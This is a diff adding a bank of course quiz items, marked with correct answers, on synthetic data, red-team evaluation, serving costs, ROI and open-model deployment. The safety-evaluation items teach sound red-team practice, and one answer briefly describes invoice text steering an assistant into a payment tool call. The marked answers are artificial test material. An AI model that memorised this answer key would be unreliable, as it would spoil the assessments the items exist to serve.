+    "id": "gen-a-q041",
+    "lesson": "gen-a-05",
+    "outcomes": [2],
+    "type": "numeric",
+    "difficulty": "medium",
+    "bloom": "apply",
+    "scenario": true,
+    "stem": "Two sentences have 9 shingles each and share 6 of them. What is their Jaccard similarity? Give a decimal.",
+    "numeric": {
+      "value": 0.5,
+      "tolerance": 0.001
+    },
+    "explanation": "The union is 9 plus 9 minus 6, that is 12, and 6 divided by 12 is 0.5. Dividing 6 by 9 ignores the union. See the lesson Synthetic data generation."
+  },
+  {
+    "id": "gen-a-q042",
+    "lesson": "gen-a-05",
+    "outcomes": [3],
+    "type": "single_choice",
+    "difficulty": "medium",
+    "bloom": "analyze",
+    "scenario": false,
+    "stem": "A team retrains a model each month using mostly the previous month's model outputs. Which risk grows, and what is the usual mitigation?",
+    "options": [
+      {
+        "text": "Higher token prices; cap the length of each generated row"
+      },
+      {
+        "text": "Slower inference; quantise the weights before each round"
+      },
+      {
+        "text": "Prompt injection; wrap training rows in clear delimiters"
+      },
+      {
+        "text": "Loss of rare cases; keep real data in every training mix",
+        "correct": true
+      }
+    ],
+    "explanation": "Repeated training on model output tends to lose the tails of the distribution, known as model collapse. See the lesson Synthetic data generation.",
+    "pool": "exit"
+  },
+  {
+    "id": "gen-a-q043",
+    "lesson": "gen-a-05",
+    "outcomes": [3],
+    "type": "single_choice",
+    "difficulty": "hard",
+    "bloom": "evaluate",
+    "scenario": true,
+    "stem": "A hospital generates 'synthetic' patient notes by giving a model real records. One output contains a rare diagnosis with an exact village and age. What is the correct view?",
+    "options": [
+      {
+        "text": "It may identify a person, so the data is not anonymous merely by being synthetic",
+        "correct": true
+      },
+      {
+        "text": "It is safe, because every row written by a model is anonymous by its construction"
+      },
+      {
+        "text": "It is safe, provided the file is labelled synthetic before it leaves the hospital"
+      },
+      {
+        "text": "It is unsafe only if the model was run on a server located outside the hospital"
+      }
+    ],
+    "explanation": "Generators can reproduce details of rare individuals. Labels and server location do not remove identifiability. See the lesson Synthetic data generation.",
+    "pool": "exit"
+  },
+  {
+    "id": "gen-a-q044",
+    "lesson": "gen-a-05",
+    "outcomes": [1],
+    "type": "single_choice",
+    "difficulty": "medium",
+    "bloom": "create",
+    "scenario": true,
+    "stem": "Generated tickets often carry labels that do not match their text. The prompt is: `Write 500 support tickets and label each one.` Which change helps most?",
+    "options": [
+      {
+        "text": "Ask for 5,000 tickets in one call so that wrong labels are averaged out"
+      },
+      {
+        "text": "Choose the label and grid cell first, then ask for text that has that label",
+        "correct": true
+      },
+      {
+        "text": "Raise the temperature so that the labels and the texts vary more widely"
+      },
+      {
+        "text": "Ask the model to sort the tickets by length before it writes the labels"
+      }
+    ],
+    "explanation": "Specifying the label first makes it follow from the instruction instead of a later guess, and per-cell generation controls coverage. See the lesson Synthetic data generation.",
+    "pool": "exit"
+  },
+  {
+    "id": "gen-a-q045",
+    "lesson": "gen-a-05",
+    "outcomes": [4],
+    "type": "single_choice",
+    "difficulty": "hard",
+    "bloom": "create",
+    "scenario": true,
+    "stem": "A team wants to know if adding synthetic rows to training helped. Which experiment answers it?",
+    "options": [
+      {
+        "text": "Train with them and report the score on a held-out synthetic set only"
+      },
+      {
+        "text": "Count the rows added and confirm that every class is now balanced evenly"
+      },
+      {
+        "text": "Train with and without them and compare both on one real held-out set",
+        "correct": true
+      },
+      {
+        "text": "Compare the training loss of the two runs and prefer the lower value"
+      }
+    ],
+    "explanation": "Only a comparison on real held-out data shows whether the augmentation improved behaviour that matters. See the lesson Synthetic data generation.",
+    "pool": "exit"
+  },
+  {
+    "id": "gen-a-q046",
+    "lesson": "gen-a-06",
+    "outcomes": [1],
+    "type": "single_choice",
+    "difficulty": "medium",
+    "bloom": "create",
+    "scenario": true,
+    "stem": "A team starting a safety evaluation of a document assistant writes tests as ideas occur to them. What should they do first?",
+    "options": [
+      {
+        "text": "Collect the longest jailbreak strings found online and replay them"
+      },
+      {
+        "text": "Run the product's unit tests twice and treat a pass as safety proof"
+      },
+      {
+        "text": "Model threats and entry points, then map tests to a harm taxonomy",
+        "correct": true
+      },
+      {
+        "text": "Ask the assistant whether it is safe and record what it answers"
+      }
+    ],
+    "explanation": "A threat model and taxonomy such as NIST AI 600-1 or the OWASP list make coverage deliberate rather than accidental. See the lesson Safety evaluation and red-team methodology."
+  },
+  {
+    "id": "gen-a-q047",
+    "lesson": "gen-a-06",
+    "outcomes": [2],
+    "type": "numeric",
+    "difficulty": "medium",
+    "bloom": "apply",
+    "scenario": true,
+    "stem": "A red team made 60 independent attempts and none succeeded. Using the rule of three, what is the approximate 95% upper bound on the success rate, as a percentage?",
+    "numeric": {
+      "value": 5,
+      "tolerance": 0.01
+    },
+    "explanation": "The bound is about 3 divided by 60, or 5 percent. Zero observed failures does not mean a zero rate. See the lesson Safety evaluation and red-team methodology."
+  },
+  {
+    "id": "gen-a-q048",
+    "lesson": "gen-a-06",
+    "outcomes": [2],
+    "type": "multiple_choice",
+    "difficulty": "hard",
+    "bloom": "analyze",
+    "scenario": true,
+    "stem": "A report says:\n\n```text\nattack prompts: 40, successful: 0\nbenign prompts: not run\ntrials per prompt: 1\n```\n\nWhich criticisms are valid? Select all that apply.",
+    "partialCredit": true,
+    "options": [
+      {
+        "text": "Over-refusal is unmeasured, so refusing everything would score the same",
+        "correct": true
+      },
+      {
+        "text": "Forty prompts with no success proves the system cannot be attacked at all"
+      },
+      {
+        "text": "Attack results are only meaningful when the model is run offline on a laptop"
+      },
+      {
+        "text": "One trial per prompt misses failures that appear only on some retries",
+        "correct": true
+      }
+    ],
+    "explanation": "Both rates and repeated trials are needed. Zero successes gives only an upper bound. See the lesson Safety evaluation and red-team methodology."
+  },
+  {
+    "id": "gen-a-q049",
+    "lesson": "gen-a-06",
+    "outcomes": [3],
+    "type": "single_choice",
+    "difficulty": "medium",
+    "bloom": "analyze",
+    "scenario": true,
+    "stem": "During an authorised test of a sandbox bot, a tester notices that it can reach the live student database. The rules of engagement name only the sandbox. What should the tester do?",
+    "options": [
+      {
+        "text": "Stop, avoid touching live data and tell the named contact at once",
+        "correct": true
+      },
+      {
+        "text": "Continue carefully and export a few rows as evidence of the problem"
+      },
+      {
+        "text": "Continue the test, since access that exists is implicitly permitted"
+      },
+      {
+        "text": "Say nothing until the final report is written at the end of the week"
+      }
+    ],
+    "explanation": "Authorisation covers only what the scope names. Real exposure goes to the contact immediately without further access. See the lesson Safety evaluation and red-team methodology."
+  },
+  {
+    "id": "gen-a-q050",
+    "lesson": "gen-a-06",
+    "outcomes": [4],
+    "type": "single_choice",
+    "difficulty": "hard",
+    "bloom": "evaluate",
+    "scenario": true,
+    "stem": "Which finding is the most actionable?",
+    "options": [
+      {
+        "text": "The model can be jailbroken with enough effort and creativity, so the product is unsafe"
+      },
+      {
+        "text": "Invoice text led to `create_payment` in 7 of 20 trials; the approval screen hides the payee",
+        "correct": true
+      },
+      {
+        "text": "Users could make the assistant misbehave, so more careful prompting should be considered"
+      },
+      {
+        "text": "The assistant sometimes does odd things with files and the team should keep an eye on it"
+      }
+    ],
+    "explanation": "A good finding names the behaviour, the evidence with a trial count and the fixable cause. See the lesson Safety evaluation and red-team methodology."
+  },
+  {
+    "id": "gen-a-q051",
+    "lesson": "gen-a-06",
+    "outcomes": [1],
+    "type": "single_choice",
+    "difficulty": "hard",
+    "bloom": "create",
+    "scenario": true,
+    "stem": "Two testers disagree whether a reply was 'unsafe', so the attack success rate differs between them. What fixes this?",
+    "options": [
+      {
+        "text": "Define success as an observable event, such as a send-email tool call occurring",
+        "correct": true
+      },
+      {
+        "text": "Let the senior tester decide each case after reading the transcript a second time"
+      },
+      {
+        "text": "Count a reply as a success whenever its tone seems willing to help the attacker"
+      },
+      {
+        "text": "Average the two testers' rates and publish that figure as the attack success rate"
+      }
+    ],
+    "explanation": "Observable outcomes make the measure repeatable. Seniority, tone and averaging keep the judgement subjective. See the lesson Safety evaluation and red-team methodology.",
+    "pool": "exit"
+  },
+  {
+    "id": "gen-a-q052",
+    "lesson": "gen-a-06",
+    "outcomes": [3],
+    "type": "multiple_choice",
+    "difficulty": "medium",
+    "bloom": "apply",
+    "scenario": true,
+    "stem": "A team has confirmed findings with attack text and some real personal data. Which handling practices are appropriate? Select all that apply.",
+    "partialCredit": true,
+    "options": [
+      {
+        "text": "Paste the full attack text into a public issue tracker so others can learn"
+      },
+      {
+        "text": "Store evidence where only named people can read it, with personal data redacted",
+        "correct": true
+      },
+      {
+        "text": "Refer to the attack in shared documents by category and trace id",
+        "correct": true
+      },
+      {
+        "text": "Send the raw transcripts to a general chat tool for faster discussion"
+      }
+    ],
+    "explanation": "Findings are sensitive. Restrict access and do not spread live exploit text or personal data. See the lesson Safety evaluation and red-team methodology.",
+    "pool": "exit"
+  },
+  {
+    "id": "gen-a-q053",
+    "lesson": "gen-a-06",
+    "outcomes": [4],
+    "type": "numeric",
+    "difficulty": "easy",
+    "bloom": "apply",
+    "scenario": true,
+    "stem": "Severity is impact times likelihood, each from 1 to 4. A finding has impact 3 and likelihood 4. What is its score?",
+    "numeric": {
+      "value": 12,
+      "tolerance": 0
+    },
+    "explanation": "Three times four is 12. The two factors are rated separately so that the reasoning is visible. See the lesson Safety evaluation and red-team methodology.",
+    "pool": "exit"
+  },
+  {
+    "id": "gen-a-q054",
+    "lesson": "gen-a-06",
+    "outcomes": [2],
+    "type": "single_choice",
+    "difficulty": "medium",
+    "bloom": "analyze",
+    "scenario": true,
+    "stem": "A report shows an attack success rate of 5% per trial and 30% per prompt, with 10 trials per prompt. What does the gap mean for a user who can retry?",
+    "options": [
+      {
+        "text": "The per-prompt figure is wrong, because it can never exceed the per-trial figure"
+      },
+      {
+        "text": "Many prompts succeed on some attempt, so retrying raises the real exposure",
+        "correct": true
+      },
+      {
+        "text": "Only 5% matters, since an attacker gets exactly one attempt in any real system"
+      },
+      {
+        "text": "The gap shows that the benign set was too small to measure refusals correctly"
+      }
+    ],
+    "explanation": "A prompt counts if any trial succeeds, so the per-prompt rate reflects what a persistent attacker can reach. See the lesson Safety evaluation and red-team methodology.",
+    "pool": "exit"
+  },
+  {
+    "id": "gen-a-q055",
+    "lesson": "gen-a-07",
+    "outcomes": [1],
+    "type": "numeric",
+    "difficulty": "medium",
+    "bloom": "apply",
+    "scenario": true,
+    "stem": "Made-up prices per 1,000 tokens: fresh input 0.50, cached input 0.10, output 2.00 units. A request has 1,000 fresh input, 3,000 cached input and 500 output tokens. What does it cost in units?",
+    "numeric": {
+      "value": 1.8,
+      "tolerance": 0.001
+    },
+    "explanation": "The parts are 0.50, 0.30 and 1.00 units, a total of 1.8. Output is the largest term although it is the fewest tokens. See the lesson Productising generative AI."
+  },
+  {
+    "id": "gen-a-q056",
+    "lesson": "gen-a-07",
+    "outcomes": [2],
+    "type": "single_choice",
+    "difficulty": "hard",
+    "bloom": "analyze",
+    "scenario": true,
+    "stem": "A semantic cache returns the answer to `Can I cancel my booking?` for the question `Can I not cancel my booking and change the date instead?` What is the right response?",
+    "options": [
+      {
+        "text": "Lower the threshold so that more questions hit the cache and costs fall further"
+      },
+      {
+        "text": "Replace it with a longer time to live, since stale entries caused this mistake"
+      },
+      {
+        "text": "Restrict it to stable public answers, raise the threshold and measure false hits",
+        "correct": true
+      },
+      {
+        "text": "Keep it as is, since close embeddings show the two questions mean the same thing"
+      }
+    ],
+    "explanation": "Close embeddings do not guarantee equal meaning. Semantic caching needs a narrow scope and measured error. See the lesson Productising generative AI."
+  },
+  {
+    "id": "gen-a-q057",
+    "lesson": "gen-a-07",
+    "outcomes": [3],
+    "type": "matching",
+    "difficulty": "medium",
+    "bloom": "apply",
+    "scenario": true,
+    "stem": "Match each event with the sensible reaction.",
+    "pairs": [
+      ["HTTP 429 with Retry-After", "Wait as told, then retry with a limit"],
+      ["HTTP 400 invalid request", "Fail without retrying and fix the request"],
+      ["Repeated 503 errors", "Open the breaker and use a fallback"],
+      ["Output fails the schema", "Retry once with the error, then fail cleanly"]
+    ],
+    "explanation": "Only transient errors benefit from retrying, and each kind of failure needs its own bounded handling. See the lesson Productising generative AI."
+  },
+  {
+    "id": "gen-a-q058",
+    "lesson": "gen-a-07",
+    "outcomes": [4],
+    "type": "single_choice",
+    "difficulty": "easy",
+    "bloom": "create",
+    "scenario": true,
+    "stem": "An assistant's refund step fails after it already looked up the order. Which message is best?",
+    "options": [
+      {
+        "text": "Say the request was processed, to avoid worrying the customer"
+      },
+      {
+        "text": "Show the raw server error so the customer can report it exactly"
+      },
+      {
+        "text": "Clear the conversation so the customer starts again from nothing"
+      },
+      {
+        "text": "Say the refund was not made, keep the request and offer a person",
+        "correct": true
+      }
+    ],
+    "explanation": "An honest error states what did not happen and the next step. A half-finished action must never look like success. See the lesson Productising generative AI."
+  },
+  {
+    "id": "gen-a-q059",
+    "lesson": "gen-a-07",
+    "outcomes": [1],
+    "type": "single_choice",
+    "difficulty": "medium",
+    "bloom": "analyze",
+    "scenario": true,
+    "stem": "A request has TTFT 0.6 s and writes 900 tokens at 60 tokens per second. The team wants shorter total time. Which change helps most?",
+    "options": [
+      {
+        "text": "Trim the input prompt, since time to first token dominates the total time"
+      },
+      {
+        "text": "Cap or shorten the output, since generation takes about 15 of the 15.6 s",
+        "correct": true
+      },
+      {
+        "text": "Stream the reply, since streaming reduces the total time to generate it"
+      },
+      {
+        "text": "Add an exact cache for the system prompt text to speed up generation"
+      }
+    ],
+    "explanation": "900 divided by 60 is 15 s of generation. Streaming improves perceived speed only. See the lesson Productising generative AI."
+  },
+  {
+    "id": "gen-a-q060",
+    "lesson": "gen-a-07",
+    "outcomes": [2],
+    "type": "single_choice",
+    "difficulty": "hard",
+    "bloom": "analyze",
+    "scenario": true,
+    "stem": "A cache key is built like this:\n\n```python docs\nkey = hash((model, prompt_version, question))\n```\n\nStudent B receives student A's fee balance. What is missing from the key?",
+    "options": [
+      {
+        "text": "The time of day at which the question was typed in"
+      },
+      {
+        "text": "The number of tokens that the model produced before"
+      },
+      {
+        "text": "The user or tenant whose data the answer depends on",
+        "correct": true
+      },
+      {
+        "text": "The name of the server that handled the first request"
+      }
+    ],
+    "explanation": "An exact cache key must include everything that changes the answer, including whose data it is. See the lesson Productising generative AI.",
+    "pool": "exit"
+  },
+  {
+    "id": "gen-a-q061",
+    "lesson": "gen-a-07",
+    "outcomes": [3],
+    "type": "single_choice",
+    "difficulty": "hard",
+    "bloom": "analyze",
+    "scenario": true,
+    "stem": "A log during a provider slowdown:\n\n```text\n10:00 1,000 requests, each tried 3 times, no backoff\n10:01 3,000 calls queued\n10:02 whole product unresponsive\n```\n\nWhich set of changes addresses the cause?",
+    "options": [
+      {
+        "text": "Five retries per request instead of three, so more calls get through"
+      },
+      {
+        "text": "No timeouts, so that slow calls are given enough time to complete"
+      },
+      {
+        "text": "A larger queue, so that every retried call can wait for its turn"
+      },
+      {
+        "text": "Backoff with jitter, a retry budget, deadlines and a circuit breaker",
+        "correct": true
+      }
+    ],
+    "explanation": "Synchronised retries multiply load. Limits and a breaker shed load while the provider recovers. See the lesson Productising generative AI.",
+    "pool": "exit"
+  },
+  {
+    "id": "gen-a-q062",
+    "lesson": "gen-a-07",
+    "outcomes": [3],
+    "type": "single_choice",
+    "difficulty": "medium",
+    "bloom": "evaluate",
+    "scenario": true,
+    "stem": "During an outage a team switches to a second model by changing one setting. The replies break the JSON parser. What was missing?",
+    "options": [
+      {
+        "text": "A longer system prompt asking the first model to stay online during the outage"
+      },
+      {
+        "text": "An evaluation of the fallback model with the same cases before it was needed",
+        "correct": true
+      },
+      {
+        "text": "A higher temperature so the second model copies the style of the first model"
+      },
+      {
+        "text": "A response cache keyed by question text only, to avoid calling any model at all"
+      }
+    ],
+    "explanation": "A fallback model needs its own evaluation, since prompts and formats do not transfer reliably. See the lesson Productising generative AI.",
+    "pool": "exit"
+  },
+  {
+    "id": "gen-a-q063",
+    "lesson": "gen-a-07",
+    "outcomes": [4],
+    "type": "single_choice",
+    "difficulty": "easy",
+    "bloom": "apply",
+    "scenario": true,
+    "stem": "A report generator takes 25 seconds. Which interface choice best respects the user?",
+    "options": [
+      {
+        "text": "Show a bare spinner and disable the whole page until it has finished"
+      },
+      {
+        "text": "Hide the delay by showing yesterday's report as though it were new"
+      },
+      {
+        "text": "Show progress in plain words, stream results and offer a stop button",
+        "correct": true
+      },
+      {
+        "text": "Cancel at 5 seconds and show a generic error without any explanation"
+      }
+    ],
+    "explanation": "Progress, streaming and control keep the user informed. Presenting old data as new is misleading. See the lesson Productising generative AI.",
+    "pool": "exit"
+  },
+  {
+    "id": "gen-a-q064",
+    "lesson": "gen-a-08",
+    "outcomes": [1],
+    "type": "single_choice",
+    "difficulty": "medium",
+    "bloom": "evaluate",
+    "scenario": true,
+    "stem": "Which candidate is the best first use of a generative model?",
+    "options": [
+      {
+        "text": "Rejecting loan applications automatically with no review of any single decision"
+      },
+      {
+        "text": "Writing long legal contracts that take as long to check as they take to write"
+      },
+      {
+        "text": "Drafting replies that agents check and edit in a fraction of the writing time",
+        "correct": true
+      },
+      {
+        "text": "Adding two numbers on a form, which a few lines of ordinary code already do"
+      }
+    ],
+    "explanation": "It has tolerance for errors and is cheap to verify. The others are high risk, unverifiable in less time or better solved without a model. See the lesson GenAI product thinking and ROI."
+  },
+  {
+    "id": "gen-a-q065",
+    "lesson": "gen-a-08",
+    "outcomes": [2],
+    "type": "numeric",
+    "difficulty": "easy",
+    "bloom": "apply",
+    "scenario": true,
+    "stem": "One-time build cost 600,000 units, monthly gross benefit 130,000 and monthly running cost 30,000. What is the payback period in months?",
+    "numeric": {
+      "value": 6,
+      "tolerance": 0
+    },
+    "explanation": "Net monthly benefit is 100,000, and 600,000 divided by 100,000 is 6. Using the gross figure would understate the period. See the lesson GenAI product thinking and ROI."
+  },
+  {
+    "id": "gen-a-q066",
+    "lesson": "gen-a-08",
+    "outcomes": [3],
+    "type": "single_choice",
+    "difficulty": "hard",
+    "bloom": "evaluate",
+    "scenario": true,
+    "stem": "A pilot of 10 volunteers cut handling time 30% against last quarter. Why is this weak evidence, and what is stronger?",
+    "options": [
+      {
+        "text": "The pilot was too long; measure for one day so that nothing else can change"
+      },
+      {
+        "text": "Handling time cannot be measured; ask the volunteers how much faster they feel"
+      },
+      {
+        "text": "Ten people always suffice; the same figure can be claimed for the whole company"
+      },
+      {
+        "text": "Volunteers and season may explain it; randomly assign tickets in the same weeks",
+        "correct": true
+      }
+    ],
+    "explanation": "A before-and-after comparison with enthusiasts is confounded. Randomisation balances other causes. See the lesson GenAI product thinking and ROI."
+  },
+  {
+    "id": "gen-a-q067",
+    "lesson": "gen-a-08",
+    "outcomes": [4],
+    "type": "single_choice",
+    "difficulty": "hard",
+    "bloom": "analyze",
+    "scenario": true,
+    "stem": "A sensitivity table for monthly net benefit:\n\n| Assumption changed | Net |\n|---|---|\n| Base case | 78,000 |\n| Adoption 70% to 30% | 10,000 |\n| Model price doubled | 69,000 |\n| Minutes saved 2.5 to 1 | -9,000 |\n\nWhat should a pilot verify first?",
+    "options": [
+      {
+        "text": "Minutes actually saved per item, since it can flip the decision",
+        "correct": true
+      },
+      {
+        "text": "Model price, since it is the only figure that a vendor controls"
+      },
+      {
+        "text": "The base case, since it is positive and so settles the question"
+      },
+      {
+        "text": "Doubled price, since it lowers the net more than anything else"
+      }
+    ],
+    "explanation": "The assumption that turns the result negative matters most. Price changes the net only slightly here. See the lesson GenAI product thinking and ROI."
+  },
+  {
+    "id": "gen-a-q068",
+    "lesson": "gen-a-08",
+    "outcomes": [2],
+    "type": "numeric",
+    "difficulty": "medium",
+    "bloom": "apply",
+    "scenario": true,
+    "stem": "40 agents could each save 20 hours a month, but only 60% adopt the tool. How many hours are saved per month?",
+    "numeric": {
+      "value": 480,
+      "tolerance": 0
+    },
+    "explanation": "40 times 20 is 800 hours, and 60 percent of that is 480. Ignoring adoption overstates the benefit. See the lesson GenAI product thinking and ROI."
+  },
+  {
+    "id": "gen-a-q069",
+    "lesson": "gen-a-08",
+    "outcomes": [1],
+    "type": "fill_blank",
+    "difficulty": "medium",
+    "bloom": "remember",
+    "scenario": false,
+    "stem": "A task suits assistance when a person can ___ the output much faster than producing it.",
+    "blanks": [["verify", "check", "review"]],
+    "explanation": "If checking costs as much as doing, there is no saving. See the lesson GenAI product thinking and ROI.",
+    "pool": "exit"
+  },
+  {
+    "id": "gen-a-q070",
+    "lesson": "gen-a-08",
+    "outcomes": [2],
+    "type": "numeric",
+    "difficulty": "hard",
+    "bloom": "apply",
+    "scenario": true,
+    "stem": "Year one: build 500,000 units, running cost 25,000 a month, gross benefit 100,000 a month. ROI is (12 months benefit minus all year-one cost) divided by all year-one cost. What is it, as a percentage?",
+    "numeric": {
+      "value": 50,
+      "tolerance": 0.1
+    },
+    "explanation": "Cost is 500,000 plus 300,000, that is 800,000, and benefit is 1,200,000. The gain 400,000 divided by 800,000 is 50 percent. See the lesson GenAI product thinking and ROI.",
+    "pool": "exit"
+  },
+  {
+    "id": "gen-a-q071",
+    "lesson": "gen-a-08",
+    "outcomes": [3],
+    "type": "multiple_choice",
+    "difficulty": "medium",
+    "bloom": "create",
+    "scenario": true,
+    "stem": "A tool drafts replies, with average handling time as the success metric. Which guardrail metrics should be tracked beside it? Select all that apply.",
+    "partialCredit": true,
+    "options": [
+      {
+        "text": "Number of prompts the team wrote during the month"
+      },
+      {
+        "text": "Number of agents who attended the launch meeting"
+      },
+      {
+        "text": "Share of tickets reopened after the reply",
+        "correct": true
+      },
+      {
+        "text": "Factual errors found in blind review of a random sample",
+        "correct": true
+      }
+    ],
+    "explanation": "Guardrails catch harm that a speed target can hide. Activity counts say nothing about quality. See the lesson GenAI product thinking and ROI.",
+    "pool": "exit"
+  },
+  {
+    "id": "gen-a-q072",
+    "lesson": "gen-a-08",
+    "outcomes": [4],
+    "type": "single_choice",
+    "difficulty": "hard",
+    "bloom": "evaluate",
+    "scenario": true,
+    "stem": "A college could buy an assistant, build one or do nothing. Which comparison is soundest?",
+    "options": [
+      {
+        "text": "Choose buying, because a vendor product removes the need to evaluate quality at all"
+      },
+      {
+        "text": "Choose building, because owning the code makes every later cost close to zero for you"
+      },
+      {
+        "text": "Compare only the licence fee with the developer salary for the first month of work"
+      },
+      {
+        "text": "Compare each with doing nothing, including run cost, data terms, exit and sensitivity",
+        "correct": true
+      }
+    ],
+    "explanation": "Doing nothing is the baseline, and both other options carry ongoing costs and risks that must be counted. See the lesson GenAI product thinking and ROI.",
+    "pool": "exit"
+  },
+  {
+    "id": "gen-a-q073",
+    "lesson": "gen-a-09",
+    "outcomes": [1],
+    "type": "single_choice",
+    "difficulty": "medium",
+    "bloom": "evaluate",
+    "scenario": true,
+    "stem": "A clinic must keep patient text on its own premises, has steady heavy load and has two engineers able to run GPUs. Which option fits best?",
+    "options": [
+      {
+        "text": "A public hosted API, since data location does not matter for patient text"
+      },
+      {
+        "text": "No model at all, since open weights cannot be run inside a private network"
+      },
+      {
+        "text": "A self-hosted open-weight model, after checking its licence and quality",
+        "correct": true
+      },
+      {
+        "text": "A hosted API with a longer prompt asking the provider not to keep the text"
+      }
+    ],
+    "explanation": "Data residency, steady load and skills favour self-hosting. A prompt is not a data agreement. See the lesson Deploying open models."
+  },
+  {
+    "id": "gen-a-q074",
+    "lesson": "gen-a-09",
+    "outcomes": [2],
+    "type": "numeric",
+    "difficulty": "hard",
+    "bloom": "apply",
+    "scenario": true,
+    "stem": "A model has 40 layers, 8 KV heads, head dimension 128 and a 16-bit (2-byte) cache. How many bytes of KV cache does one token need?",
+    "numeric": {
+      "value": 163840,
+      "tolerance": 0
+    },
+    "explanation": "Per token it is 2 times 40 times 8 times 128 times 2 bytes, which is 163,840. The first factor of 2 covers keys and values. See the lesson Deploying open models."
+  },
+  {
+    "id": "gen-a-q075",
+    "lesson": "gen-a-09",
+    "outcomes": [3],
+    "type": "single_choice",
+    "difficulty": "medium",
+    "bloom": "analyze",
+    "scenario": true,
+    "stem": "A server reserves a contiguous cache for the maximum length of every request, and most requests are short. Which technique targets the waste?",
+    "options": [
+      {
+        "text": "Speculative decoding with a small model that drafts the next tokens"
+      },
+      {
+        "text": "A higher temperature so that replies end sooner and free their space"
+      },
+      {
+        "text": "Streaming the reply, which releases cache memory as each token is sent"
+      },
+      {
+        "text": "Paged allocation of the cache in fixed-size blocks as it is needed",
+        "correct": true
+      }
+    ],
+    "explanation": "Paged attention allocates blocks on demand, like virtual memory, so reserved but unused space shrinks. See the lesson Deploying open models."
+  },
+  {
+    "id": "gen-a-q076",
+    "lesson": "gen-a-09",
+    "outcomes": [4],
+    "type": "single_choice",
+    "difficulty": "hard",
+    "bloom": "create",
+    "scenario": true,
+    "stem": "A deployment runs:\n\n```sh docs\nvllm serve example-org/example-model --host 0.0.0.0\n```\n\nThe port is open to the internet. What is the best correction?",
+    "options": [
+      {
+        "text": "Put it behind an authenticating gateway with TLS, limits and logging",
+        "correct": true
+      },
+      {
+        "text": "Keep it open but choose a port number that attackers are unlikely to try"
+      },
+      {
+        "text": "Keep it open since an OpenAI-compatible interface includes its own security"
+      },
+      {
+        "text": "Add a system prompt telling the model to refuse requests from strangers"
+      }
+    ],
+    "explanation": "A model server must not be exposed directly. Obscure ports, interface compatibility and prompts do not authenticate anyone. See the lesson Deploying open models."
+  },
+  {
+    "id": "gen-a-q077",
+    "lesson": "gen-a-09",
+    "outcomes": [2],
+    "type": "numeric",
+    "difficulty": "easy",
+    "bloom": "apply",
+    "scenario": false,
+    "stem": "About how many gigabytes do the weights of a 7 billion parameter model take at 8 bits per parameter (1 GB = 10^9 bytes)?",
+    "numeric": {
+      "value": 7,
+      "tolerance": 0.1
+    },
+    "explanation": "At one byte per parameter, 7 billion parameters need about 7 GB, before the KV cache and other overhead. See the lesson Deploying open models."
+  },
+  {
+    "id": "gen-a-q078",
+    "lesson": "gen-a-09",
+    "outcomes": [1],
+    "type": "numeric",
+    "difficulty": "hard",
+    "bloom": "analyze",
+    "scenario": true,
+    "stem": "Self-hosting costs a fixed 150,000 units a month. A hosted API costs 0.50 units per 1,000 tokens. How many million tokens a month are needed to break even?",
+    "numeric": {
+      "value": 300,
+      "tolerance": 0.1
+    },
+    "explanation": "150,000 divided by 0.50 gives 300,000 thousand tokens, that is 300 million. Peak capacity and staffing must still be checked. See the lesson Deploying open models.",
+    "pool": "exit"
+  },
+  {
+    "id": "gen-a-q079",
+    "lesson": "gen-a-09",
+    "outcomes": [3],
+    "type": "matching",
+    "difficulty": "medium",
+    "bloom": "understand",
+    "scenario": false,
+    "stem": "Match each serving technique with what it does.",
+    "pairs": [
+      ["Continuous batching", "Lets requests join and leave the batch at each step"],
+      ["Prefix caching", "Reuses work for a shared opening prompt"],
+      ["Speculative decoding", "Verifies tokens drafted by a smaller model"],
+      ["Quantisation", "Stores weights in fewer bits"]
+    ],
+    "explanation": "Each technique saves a different resource: idle GPU time, repeated computation, decoding steps or memory. See the lesson Deploying open models.",
+    "pool": "exit"
+  },
+  {
+    "id": "gen-a-q080",
+    "lesson": "gen-a-09",
+    "outcomes": [1],
+    "type": "single_choice",
+    "difficulty": "medium",
+    "bloom": "evaluate",
+    "scenario": true,
+    "stem": "A developer says: `The family has an Apache 2.0 model, so this larger model of the same family is Apache 2.0 too.` What should the reviewer say?",
+    "options": [
+      {
+        "text": "Check the licence of the exact model file, since terms vary within a family",
+        "correct": true
+      },
+      {
+        "text": "Agree, since a family name guarantees one licence for all of its members"
+      },
+      {
+        "text": "Agree if the weights can be downloaded without paying any fee to the vendor"
+      },
+      {
+        "text": "Disagree, since no open-weight model may ever be used in a commercial product"
+      }
+    ],
+    "explanation": "Publishers use different terms for different models and versions. Free download says nothing about the permitted use. See the lesson Deploying open models.",
+    "pool": "exit"
+  },
+  {
+    "id": "gen-a-q081",
+    "lesson": "gen-a-09",
+    "outcomes": [3],
+    "type": "single_choice",
+    "difficulty": "hard",
+    "bloom": "create",
+    "scenario": true,
+    "stem": "To save memory a team deploys a 4-bit version of a model that passed its tests at 16 bits. Tamil answers get worse. What step was skipped?",
+    "options": [
+      {
+        "text": "Increasing the context length so the quantised model sees more text"
+      },
+      {
+        "text": "Renaming the model so that users do not expect the earlier quality"
+      },
+      {
+        "text": "Re-running the evaluation, by language slice, on the quantised model",
+        "correct": true
+      },
+      {
+        "text": "Adding more concurrent users to average out the weaker responses"
+      }
+    ],
+    "explanation": "Quantisation can lower quality unevenly across tasks and languages, so the exact deployed artefact must be evaluated. See the lesson Deploying open models.",
+    "pool": "exit"
+  }
+]
